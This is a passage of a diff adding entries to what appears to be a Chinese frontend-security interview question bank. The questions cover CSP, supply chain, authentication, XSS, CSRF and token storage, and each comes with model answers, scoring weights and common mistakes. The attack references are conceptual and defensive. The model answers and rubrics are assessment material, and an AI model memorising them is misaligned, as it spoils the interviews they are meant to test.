是常见妥协点，风险远低于脚本。\n- 落地顺序：先 `Content-Security-Policy-Report-Only` 收集报告，收敛白名单后再切正式头。",
+      "scoring": "- 说明作用（40%）\n- 写出配置（40%）\n- 解释指令（20%）\n\n---",
+      "mistakes": "- 配置里 `script-src` 带 `'unsafe-inline'` 还声称能防 XSS——内联脚本放行后，注入型 XSS 最依赖的执行路径不受任何限制。\n- 只配 `script-src` 忽略 `base-uri`、`object-src`、`form-action`，攻击者用 `<base href>` 把相对路径脚本指向自己的服务器绕过。\n- 不配置 `report-uri`/`report-to`，违规静默发生，被攻击时无据可查。",
+      "followUps": "",
+      "related": "",
+      "resources": "",
+      "oralAnswer": "> CSP（Content Security Policy）用于防御 XSS 和数据注入，限制页面可以加载的资源来源。\n\n---\n\n<a id=\"FB-31-SE-B-001\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-011"
+    },
+    {
+      "id": "FB-31-SE-B-001",
+      "title": "什么是供应链安全？前端如何防护？",
+      "type": "SE",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "CSP",
+        "XSS",
+        "SDL",
+        "Token",
+        "CSRF"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "什么是供应链安全？前端如何防护。",
+      "answer": "供应链安全指保护软件从\"依赖引入→构建→分发→运行\"全链路不被投毒。前端供应链比后端更脆弱：产物直接分发到所有用户的浏览器，一次投毒立即影响全部在线用户。\n\n前端特有的攻击面：\n- **npm 依赖**：恶意包投毒（event-stream、ua-parser-js 事件）、typosquatting 抢注相似包名、依赖的 postinstall 脚本在安装时执行任意命令。\n- **CDN 资源**：第三方 JS CDN 被篡改，所有引用站点同时中招。\n- **构建与 CI**：CI 凭据泄露、构建镜像被替换、产物上传 bucket 权限过宽。\n- **账号体系**：维护者 npm 账号被盗后发布恶意 minor 版本，自动升级机制直接拉取。\n\n防护措施（按链路组织）：\n1. **引入前**：新依赖评审（下载量、维护者活跃度、是否有 postinstall、License）；用私有 registry/代理仓库做唯一入口。\n2. **安装时**：lockfile 必须提交并审查变更；CI 用 `npm ci` 而非 `npm install`；默认 `--ignore-scripts`，个别需要的显式审批。\n3. **持续监控**：CI 集成 `npm audit`/Snyk/OSV-Scanner，高危漏洞阻断构建；维护 SBOM（软件物料清单）便于应急时秒级定位影响面。\n4. **运行时**：CDN 脚本加 SRI `integrity` 校验；CSP 限制脚本来源与数据外发通道，投毒代码即使混进来也难外传数据。",
+      "scoring": "- 解释概念（30%）\n- 列举防护措施（50%）\n- 结合自身经验（20%）\n\n---",
+      "mistakes": "- 认为 `npm audit` 没有高危就等于安全——audit 只覆盖**已披露**漏洞，防不了刚发布几小时的投毒版本。\n- 直接 `<script src=\"https://cdn.xxx/lib.js\">` 引用第三方脚本，不加 SRI、不锁版本，CDN 被篡改即全站沦陷。\n- 忽略依赖的 postinstall 脚本：它在安装时就拥有本机（含 CI 机器）的全部权限，是投毒者最喜欢的执行入口。",
+      "followUps": "",
+      "related": "",
+      "resources": "",
+      "oralAnswer": "> 供应链安全指防止第三方依赖、工具、CDN 资源被篡改或植入恶意代码。 前端防护措施包括：依赖审计、lockfile、SRI、私有 registry、定期更新、关键依赖源码审查。\n\n---\n\n<a id=\"FB-31-SE-B-002\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-B-001"
+    },
+    {
+      "id": "FB-31-SE-B-002",
+      "title": "前端如何处理用户身份认证安全？",
+      "type": "SE",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "CSP",
+        "XSS",
+        "SDL",
+        "Token",
+        "CSRF"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "前端如何处理用户身份认证安全。",
+      "answer": "前端身份认证安全的核心是四件事：凭证怎么拿、怎么存、怎么带、怎么废。\n\n1. **认证流程**：优先 OAuth 2.0 授权码 + PKCE，或标准账号密码 + 服务端会话；凭证绝不出现在 URL 里。\n2. **凭证存储**：\n   - 推荐 BFF 模式：Token 放服务端会话，浏览器只持有 `HttpOnly + Secure + SameSite` 的会话 Cookie，JS 完全摸不到凭证，XSS 窃取面最小。\n   - 纯 SPA 必须自持 Token 时：Access Token 短效（分钟级）存内存，Refresh Token 由服务端写入 HttpOnly Cookie 并做轮转。\n   - 避免 localStorage 存 Token——任何一次 XSS 都能直接读走。\n3. **传输**：全站 HTTPS；Token 走 Authorization 头，不走 URL query（会进浏览器历史、服务端日志和 Referer）。\n4. **登出与失效**：调后端接口使会话/Token 失效，再清前端状态；改密、换绑等敏感操作后吊销旧凭证。\n5. **增强**：高风险操作二次认证（短信/扫码）；登录支持 MFA；异常登录（异地、新设备）触发风控提醒。\n6. **边界意识**：前端可以做\"是否已登录\"的 UI 判断，但权限永远以后端接口校验为准——前端一切判断都可被绕过。",
+      "scoring": "- Token 存储（40%）\n- 认证流程（30%）\n- 权限控制（30%）\n\n---",
+      "mistakes": "- 为\"防 CSRF\"把 Token 放 localStorage——用一个会被 XSS 一键窃取的方案，去防一个 SameSite+Token 就能低成本防住的风险。\n- 前端解析 JWT payload 里的 role 直接控制管理入口，后端接口不校验——改一下本地数据就完成\"提权\"。\n- 登出只清前端状态不调后端失效接口，Token 在有效期内仍可被重放。",
+      "followUps": "",
+      "related": "",
+      "resources": "",
+      "oralAnswer": "> - Access Token 短期有效，尽量存内存。 - Refresh Token 存 HttpOnly Cookie。 - 使用 OAuth 2.0 + PKCE 流程。 - 服务端做最终权限校验。\n\n---\n\n<a id=\"FB-31-SE-A-002\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-B-002"
+    },
+    {
+      "id": "FB-31-SE-A-002",
+      "title": "什么是安全左移？前端如何实践？",
+      "type": "SE",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "CSP",
+        "XSS",
+        "SDL",
+        "Token",
+        "CSRF"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "什么是安全左移？前端如何实践。",
+      "answer": "安全左移（Shift Left Security）是把安全活动从\"上线前集中测试\"提前到需求、设计、编码阶段。核心逻辑：修复成本随阶段指数上升——设计阶段改一个方案的成本，远低于线上被打穿后的应急成本。\n\n前端各阶段落地：\n1. **需求**：识别涉及的敏感数据（PII、支付信息）、合规要求（个保法/GDPR）、计划引入的第三方依赖清单。\n2. **设计**：威胁建模（STRIDE）；定安全基线——CSP 策略、Cookie 属性、权限模型、\"密钥不落前端\"。\n3. **编码**：ESLint 安全规则（eslint-plugin-security、`no-eval`）；统一请求封装自动带 CSRF Token；统一转义/净化组件；Code Review 加安全 Checklist。\n4. **测试**：CI 集成 SAST（Semgrep/CodeQL）、依赖扫描（npm audit/Snyk）、Secret 扫描（gitleaks）；核心流程补安全用例（XSS payload、越权请求）。\n5. **发布**：安全响应头核验、SRI、灰度发布 + 异常告警。\n6. **运营**：CSP 报告监控、漏洞修复 SLA、复盘进知识库。\n\n关键点：左移不是\"买扫描工具\"，而是把检查点嵌进现有流程（pre-commit、CI、设计评审），让不安全的代码在合并前就失败，且不给开发者增加额外流程负担。",
+      "scoring": "- 解释概念（30%）\n- 分阶段说明（50%）\n- 工具举例（20%）\n\n---",
+      "mistakes": "- 把左移等同于\"在 CI 里加一个扫描工具\"——误报没人处理，两周后团队集体忽略告警，工具沦为摆设。\n- 所有安全活动仍堆在发布前的渗透测试，发现架构级问题（如密钥方案）时返工成本极高，恰好违背了左移的初衷。\n- 扫描规则一刀切全部 error 阻断，业务方为赶节点绕过 CI，安全流程名存实亡——门禁要分级：高危阻断、中危限期、低危记录。",
+      "followUps": "",
+      "related": "",
+      "resources": "",
+      "oralAnswer": "> 安全左移指将安全实践融入软件开发生命周期的早期阶段。 前端实践包括：需求阶段识别敏感数据、设计阶段威胁建模、编码阶段安全规范、CI 阶段 SAST/依赖审计、发布前渗透测试。\n\n---\n\n<a id=\"FB-31-SD-A-001\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-A-002"
+    },
+    {
+      "id": "FB-31-SD-A-001",
+      "title": "如何设计一个隐私合规的前端应用？",
+      "type": "SD",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "CSP",
+        "XSS",
+        "SDL",
+        "Token",
+        "CSRF"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "如何设计一个隐私合规的前端应用。",
+      "answer": "设计思路是把法律条款（个保法/GDPR）逐条翻译成可落地的技术控制项：\n\n1. **数据分类分级先行**：列出应用涉及的全部数据（标识符、行为数据、PII、敏感 PII），为每类定采集、存储、传输策略——不分类就谈不上\"最小化\"。\n2. **告知与同意（Consent）**：\n   - 首屏隐私弹窗/横幅说明采集目的与范围；用户未同意前，埋点、广告等非必要脚本一律不加载（用 CMP 或自研 consent gate 控制脚本注入）。\n   - 同意可撤回，撤回后停止采集并清理已存数据。\n3. **数据最小化**：表单只收必需字段；埋点字段白名单制，禁止自由上报整个对象；身份证、手机号展示默认打码。\n4. **存储安全**：PII 不进 localStorage；必须本地缓存的加 TTL 并到期清理；提供账号注销时的本地数据清除。\n5. **传输与日志**：全站 TLS；埋点与错误日志脱敏（手机号中间四位、用户 ID 假名化）；错误堆栈和面包屑不带用户输入。\n6. **用户权利入口**：提供数据导出、更正、删除的自助入口——个保法与 GDPR 都强制要求。\n7. **第三方治理**：SDK 准入评审其采集行为并公示 SDK 清单；涉及出境的数据走合规评估。\n\n架构产出物：数据流图（标注 PII 流向）、consent 状态机、埋点字段白名单、日志脱敏中间件。",
+      "scoring": "- 原则说明（40%）\n- 前端实践（40%）\n- 合规意识（20%）\n\n---",
+      "mistakes": "- 默认全量加载埋点和广告脚本，再提供\"退出\"选项——违反\"事前同意/默认最小化\"，是监管处罚的高发点。\n- 把隐私合规等同于\"页脚挂一个隐私政策链接\"，技术上没有任何控制项。\n- 埋点 SDK 直接上报完整 URL 和表单内容，PII 经第三方平台出境而团队不自知。",
+      "followUps": "",
+      "related": "",
+      "resources": "",
+      "oralAnswer": "> - 数据最小化：只收集必要数据。 - 告知同意：明确告知用户数据用途并获得同意。 - 敏感数据不存本地：避免 localStorage 存 Token、PII。 - 可撤回：提供撤回同意入口。\n\n---\n\n<a id=\"FB-31-CO-A-008\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SD-A-001"
+    },
+    {
+      "id": "FB-31-CO-A-008",
+      "title": "第三方脚本有哪些风险？如何治理？",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "CSP",
+        "XSS",
+        "SDL",
+        "Token",
+        "CSRF"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "第三方脚本有哪些风险？如何治理。",
+      "answer": "第三方脚本（埋点、客服、广告、AB 测试）运行在与主站完全相同的 JS 上下文里，拥有几乎全部能力：读 DOM、读非 HttpOnly Cookie、读 localStorage、监听键盘、发起任意请求。它不是\"功能组件\"，而是\"有完整权限的外部代码贡献者\"。\n\n风险：\n1. **数据窃取**：读取表单输入（密码框、银行卡号）与会话数据。\n2. **页面篡改**：替换按钮、插入钓鱼浮层、挂马挖矿。\n3. **供应链投毒**：服务商被入侵，引用方集体受害（如 Ticketmaster 因客服脚本被拖库事件）。\n4. **可用性**：脚本阻塞渲染、报错拖垮主站。\n5. **合规**：未经同意采集用户数据，法律责任主体是你而不是服务商。\n\n治理方案：\n- **准入**：新脚本评审来源、采集行为、SLA，登记到脚本清单。\n- **运行时约束**：CSP `script-src` 精确白名单；CDN 引用加 SRI（内容固定的版本化资源）；收银台等核心页面原则上零第三方脚本。\n- **隔离**：能用 iframe sandbox 就不用直引；埋点类可用 Partytown 搬到 Web Worker，收回主线程 DOM 访问权。\n- **监控与降级**：性能监控其加载耗时与报错；超时/失败降级跳过，不阻塞主流程；CSP 报告观察其新增的外联域名。\n- **变更审计**：第三方脚本内容随时在变，定期 Diff 或接入变更监控。",
+      "scoring": "- 风险识别（30%）\n- 治理措施（50%）\n- 实际案例（20%）\n\n---",
+      "mistakes": "- 因为\"是大厂 SDK\"就无条件信任——历史投毒事件里被攻破的恰恰常是知名服务商。\n- 图省事给 `script-src` 加宽域名甚至 `*`，CSP 白名单形同虚设。\n- 第三方脚本同步阻塞加载且无超时降级，服务商故障直接拖垮主站首屏。",
+      "followUps": "",
+      "related": "",
+      "resources": "",
+      "oralAnswer": "> 风险：窃取数据、篡改页面、引入漏洞、影响性能。 治理： - CSP 限制脚本来源。 - 使用 SRI 校验。 - iframe/Shadow DOM 隔离。\n\n<a id=\"FB-31-CO-B-012\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-008"
+    },
+    {
+      "id": "FB-31-CO-B-012",
+      "title": "前端常见安全威胁有哪些",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "XSS",
+        "CSRF",
+        "安全",
+        "前端威胁",
+        "注入"
+      ],
+      "frequency": "high",
+      "duration": "3-5 分钟",
+      "description": "请列举前端常见的安全威胁及基本防护思路。",
+      "answer": "按攻击目标分类梳理，每类给出原理一句话 + 防御一句话：\n\n1. **XSS（跨站脚本）**：恶意脚本注入页面执行，窃取凭证、冒充操作。防御：输出编码、避免危险 API、CSP、HttpOnly Cookie。\n2. **CSRF（跨站请求伪造）**：借用户登录态自动携带 Cookie 发起非预期请求。防御：SameSite Cookie、CSRF Token、Origin 校验、敏感操作二次确认。\n3. **点击劫持**：iframe 透明覆盖诱导误点。防御：X-Frame-Options / CSP frame-ancestors。\n4. **注入类**：SQL 注入（后端主防，前端参数校验辅助）、服务端模板注入（不拼用户输入进模板）。\n5. **敏感信息泄露**：密钥硬编码进 bundle、生产 sourcemap 公开、URL 带 Token、日志带 PII。防御：密钥放 BFF、secret 扫描、日志脱敏。\n6. **供应链攻击**：恶意 npm 包、CDN 脚本被篡改。防御：lockfile、依赖审计、SRI、私有 registry。\n7. **开放重定向**：跳转参数不校验被用于钓鱼。防御：白名单校验跳转目标。\n8. **不安全的依赖**：使用有已知 CVE 的旧版本库。防御：SCA 持续扫描与修复 SLA。\n\n共性原则：前端的代码和数据对用户/攻击者完全可见、可改、可绕过，所以前端做体验层与收敛层防护，后端必须做最终校验——这就是\"前端安全\"的根本出发点。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：XSS、CSRF 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 只背出 XSS 和 CSRF 两个词，问到点击劫持、开放重定向、供应链投毒时说不出原理和防御。\n- 认为\"用了 React/Vue 自动转义就不会有 XSS\"，忽略 v-html/dangerouslySetInnerHTML、动态 href（javascript: 协议）这些框架明确交还给开发者的口子。\n- 认为安全是后端的事、前端只管调接口——XSS、敏感信息泄露、供应链的主战场恰恰在前端。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> XSS；CSRF；点击劫持；敏感信息泄露；供应链攻击；不安全依赖与过期库。同时要避免认为安全只是后端的事。\n\n---\n\n<a id=\"FB-31-CO-A-009\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-012"
+    },
+    {
+      "id": "FB-31-CO-A-009",
+      "title": "XSS 的类型与防护措施",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "XSS",
+        "反射型",
+        "存储型",
+        "DOM 型",
+        "CSP"
+      ],
+      "frequency": "high",
+      "duration": "5-8 分钟",
+      "description": "请说明 XSS 的分类及前端如何防御。",
+      "answer": "三种类型的本质区别是\"恶意脚本从哪里来、经不经过服务端\"：\n\n- **反射型**：payload 在 URL 里，服务端未转义直接回显。需诱导点击，不持久，如搜索结果页 `?q=<script>...`。\n- **存储型**：payload 存进数据库（评论、昵称、富文本），所有浏览者触发，危害最大，可形成蠕虫（参考 MySpace Samy 蠕虫）。\n- **DOM 型**：完全在前端发生，不可信数据（location.hash、postMessage、localStorage）从 source 流入 `innerHTML`、`eval`、`document.write`、`location.href` 等 sink，服务端日志都看不到痕迹。\n\n防御分层：\n1. **输出编码是第一道也是最重要的防线**：HTML 上下文转义 `<>&\"'`；JS 字符串、URL、CSS 上下文各有编码规则；优先用框架插值的默认转义。\n2. **危险 API 管控**：`v-html`/`dangerouslySetInnerHTML`/`innerHTML` 的内容必须过 DOMPurify；动态 href 要拦 `javascript:` 协议。\n3. **CSP 兜底**：`script-src` 白名单 + nonce、禁内联脚本，注入的脚本执行不了。\n4. **Cookie 加固**：HttpOnly 让 XSS 偷不到会话，把损失从\"账号被盗\"降为\"页面被改\"。\n5. **新机制**：Trusted Types 从浏览器层面强制 DOM sink 必须经过净化函数。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：反射型、存储型 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 分不清 DOM 型与反射型：DOM 型不需要服务端回显，用\"服务端转义输出\"回答 DOM XSS 是答非所问。\n- 把防御理解成\"过滤 `<script>` 字符串\"，不知道 `<img onerror>`、事件属性、`javascript:` 伪协议、大小写与编码变形等绕过方式。\n- 认为框架默认转义就高枕无忧，忽略 `v-html`、`dangerouslySetInnerHTML`、动态拼接 href 这些框架明确\"由开发者负责\"的出口。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 反射型；存储型；DOM 型；防御；避免 v-html/innerHTML 处理不可信内容；使用现代框架默认转义。同时要避免只依赖输入过滤。\n\n---\n\n<a id=\"FB-31-CO-A-010\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-009"
+    },
+    {
+      "id": "FB-31-CO-A-010",
+      "title": "CSRF 的原理与防御",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "CSRF",
+        "Token",
+        "SameSite",
+        "Cookie",
+        "防御"
+      ],
+      "frequency": "high",
+      "duration": "5-8 分钟",
+      "description": "请解释 CSRF 攻击原理及前端配合防御的方法。",
+      "answer": "原理：浏览器向目标站点发请求时会自动携带该站点的 Cookie。攻击者诱导已登录用户访问恶意页面，页面里自动提交表单或发请求到目标站点——服务端看到的 Cookie 完全合法，无法区分用户本意还是被诱导。危害取决于会话能干什么：改邮箱、转账、发帖。\n\n与 XSS 的区别：XSS 是\"脚本在目标站点内运行\"，能读到 Cookie；CSRF 是\"请求从别的站点发出但带着合法凭证\"，攻击者拿不到 Cookie 内容，只是借用。\n\n防御（核心思路：让跨站发起的请求缺少一个攻击者拿不到的东西）：\n1. **SameSite Cookie**：`Lax`（现代浏览器默认，跨站 POST/iframe/fetch 不带）、`Strict`（更严）、`None` 必须配 `Secure`。挡住绝大多数场景。\n2. **CSRF Token**：服务端下发随机 Token，前端放自定义头或表单隐藏域提交，服务端校验。攻击者受同源策略限制读不到这个值。\n3. **自定义头约束**：要求请求带 `X-Requested-With` 等自定义头——跨站表单发不了自定义头，fetch 发则触发预检。\n4. **Origin/Referer 校验**：服务端校验来源域。\n5. **敏感操作二次确认**：验证码、密码、扫码，攻击者无法预知。\n\n前端配合点：写操作不用 GET；fetch 显式控制 `credentials`；axios 配 `xsrfCookieName/xsrfHeaderName`。\n\n残余风险要知道：Chrome 对新写入不足 2 分钟的 Lax Cookie 在跨站 POST 时仍放行（Lax+POST 豁免）；旧浏览器不识别 SameSite；同站不同子域不受 SameSite 限制。所以 SameSite 不能替代 Token。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：原理、防御 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 认为\"接口都是 JSON fetch 请求，表单发不出 JSON，天然免疫\"——`Content-Type: text/plain` 的 POST 是简单请求不触发预检，body 照样打到服务端。\n- 把 CSRF Token 放普通 Cookie 里就觉得完事：浏览器会自动带 Cookie，攻击者请求里照样有它——双重提交必须要求\"头里的值 = Cookie 里的值\"，而攻击者跨站写不了自定义头。\n- 用 GET 实现写操作（`GET /transfer?to=x`），一张 `<img src>` 就能触发，防线未建先漏。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 原理；防御；SameSite=Strict/Lax 限制第三方 Cookie 携带；敏感操作加二次验证；前端避免 GET 请求做写操作。同时要避免只靠前端校验。\n\n---\n\n<a id=\"FB-31-SE-P-004\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-010"
+    },
+    {
+      "id": "FB-31-SE-P-004",
+      "title": "内容安全策略 CSP 如何配置",
+      "type": "SE",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "CSP",
+        "XSS",
+        "策略",
+        "指令",
+        "报告"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "请说明 CSP 的作用、常用指令及部署建议。",
+      "answer": "配置思路：先确定\"页面正常运行需要哪些来源\"，再逐项指令收紧，用报告机制兜底。\n\n核心指令与建议值：\n- `default-src 'self'`：未单独声明的资源类型的兜底。\n- `script-src 'self' 'nonce-xxx'`：最关键的一条；禁内联，用 nonce/hash 放行必需内联脚本；可评估 `'strict-dynamic'` 让受信脚本的子加载受信。\n- `object-src 'none'`：禁插件，基本无副作用。\n- `base-uri 'self'`：防 `<base>` 标签劫持相对路径，低成本高收益。\n- `frame-ancestors 'none'/'self'`：替代 X-Frame-Options 防点击劫持。\n- `img-src 'self' data: https:`：图片通常需要放宽。\n- `connect-src 'self' https://api.xxx.com`：收紧数据外发通道，投毒脚本拿到数据也传不出去。\n- `form-action 'self'`：防表单被劫持提交到外部。\n- `upgrade-insecure-requests`：HTTPS 站点自动升级 http 子资源。\n- `report-to`/`report-uri`：违规上报，观察期与长期监控都要。\n\n部署节奏：\n1. 先以 `Content-Security-Policy-Report-Only` 灰度收集 1-2 周报告；\n2. 收敛白名单，把内联脚本改造为 nonce/hash 或外置；\n3. 切正式 `Content-Security-Policy`，保留上报；\n4. CI 加规则：新增外链域名需评审。\n\n注意：`<meta>` 方式不支持 `frame-ancestors`、`report-uri` 等指令，正式方案必须用响应头。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：CSP 限制页面可加载的资源来源，减少 XSS 危害、default-src、script-src、style-src、img-src、connect-src 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- `script-src` 里出现 `*`、`https:` 宽域或 `'unsafe-inline'`，CSP 对 XSS 的约束力直接归零。\n- 跳过 Report-Only 直接 enforce，第三方脚本被拦导致支付、客服等核心功能线上故障。\n- 只配 `script-src`/`default-src`，漏掉 `base-uri` 和 `object-src`，留下教科书级绕过通道。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> CSP 限制页面可加载的资源来源，减少 XSS 危害；default-src、script-src、style-src、img-src、connect-src；避免 unsafe-inline 和 unsafe-eval；report-uri/report-to 收集违规报告；先 report-only 模式验证，再 enforcing。同时要避免CSP 过宽等于没配。\n\n---\n\n<a id=\"FB-31-SE-A-003\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-P-004"
+    },
+    {
+      "id": "FB-31-SE-A-003",
+      "title": "前端如何安全存储 Token",
+      "type": "SE",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "Token",
+        "localStorage",
+        "Cookie",
+        "HttpOnly",
+        "安全"
+      ],
+      "frequency": "high",
+      "duration": "3-5 分钟",
+      "description": "请比较 Token 存储方式的安全性。",
+      "answer": "先明确威胁模型：localStorage 怕 XSS（同源 JS 可读），Cookie 怕 CSRF（自动携带）——两者防的是不同的攻击，选型就是做取舍。\n\n| 方案 | XSS 下是否可读 | CSRF 风险 | 适用 |\n|------|--------------|----------|------|\n| localStorage | 是，一击即走 | 无（不自动携带） | 不推荐存 Token |\n| 内存（JS 变量） | 刷新即失，最难偷 | 无 | 纯 SPA 的 Access Token |\n| HttpOnly Cookie | 否 | 有，需 SameSite+Token 配合 | 推荐（配合 BFF） |\n\n推荐架构（按安全性从高到低）：\n1. **BFF 模式**：浏览器只持有 `HttpOnly + Secure + SameSite=Lax` 会话 Cookie，Token 存在 BFF/服务端，前端 JS 永远接触不到——同时消灭 XSS 窃取和大部分 CSRF。\n2. **纯 SPA**：Access Token 短效（5-15 分钟）存内存；Refresh Token 由服务端签发进 HttpOnly Cookie，并做轮转（每次刷新发新的、旧的作废，可检测重放）。\n3. **进阶**：Token 放进 Web Worker，主线程通过 postMessage 委托发请求，缩小 XSS 读取面。\n\n配套措施：Token 绑定设备指纹；敏感操作重新认证；登出时后端吊销；绝对不在 URL query 传 Token（会进浏览器历史、服务端日志、Referer）。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：HttpOnly Cookie、localStorage 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 因为\"Cookie 有 CSRF 风险\"就把 Token 放 localStorage——用可被 XSS 一键窃取的方案防一个低成本可防的风险，捡芝麻丢西瓜。\n- Refresh Token 也放 localStorage 且长期有效、无轮转，被偷一次即永久接管账号。\n- 把 Token 拼在 URL 上做\"免登链接\"，Token 随即出现在 Nginx access.log、浏览器历史和 Referer 头里。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> HttpOnly Cookie；localStorage；sessionStorage；Access Token 短有效期，Refresh Token 用 HttpOnly；敏感操作加绑定设备/IP/指纹验证。同时要避免所有 Token 放 localStorage。\n\n---\n\n<a id=\"FB-31-SE-P-005\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-A-003"
+    },
+    {
+      "id": "FB-31-SE-P-005",
+      "title": "前端供应链安全治理",
+      "type": "SE",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "供应链",
+        "npm",
+        "审计",
+        "SBOM",
+        "依赖"
+      ],
+      "frequency": "high",
+      "duration": "8-15 分钟",
+      "description": "请说明前端如何防范供应链攻击。",
